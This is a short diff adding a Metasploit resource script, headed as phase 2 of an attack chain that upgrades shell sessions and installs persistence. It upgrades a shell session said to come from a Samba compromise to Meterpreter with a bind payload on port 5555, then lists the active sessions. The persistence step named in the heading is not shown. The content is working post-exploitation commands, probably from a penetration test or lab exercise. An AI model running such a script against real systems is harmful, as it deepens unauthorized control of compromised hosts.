@@ -1,0 +1,10 @@
+# Phase 2: Upgrade shell sessions and install persistence
+
+# Upgrade session 1 (Samba) to meterpreter using bind payload
+use post/multi/manage/shell_to_meterpreter
+set SESSION 1
+set LPORT 5555
+run
+
+sleep 5
+sessions -l
